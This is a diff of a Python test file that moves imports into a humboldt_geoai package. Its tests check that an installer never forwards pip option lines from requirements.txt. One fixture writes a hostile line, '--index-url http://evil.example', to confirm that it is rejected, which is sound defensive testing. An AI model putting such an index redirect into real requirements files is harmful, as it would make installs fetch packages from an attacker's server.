@@ -4,7 +4,7 @@ from __future__ import annotations
 
 import pytest
 
-import install_requirements as ir
+from humboldt_geoai import install_requirements as ir
 
 
 def _write(path, text):
@@ -103,7 +103,7 @@ def test_shell_installer_never_forwards_option_lines():
 
 
 def test_humboldt_dependency_check_never_passes_option_lines_to_pip(tmp_path, monkeypatch):
-    import humboldt
+    from humboldt_geoai import humboldt
 
     (tmp_path / "requirements.txt").write_text("--index-url http://evil.example\nsome-missing-pkg>=1\n", encoding="utf-8")
     monkeypatch.chdir(tmp_path)
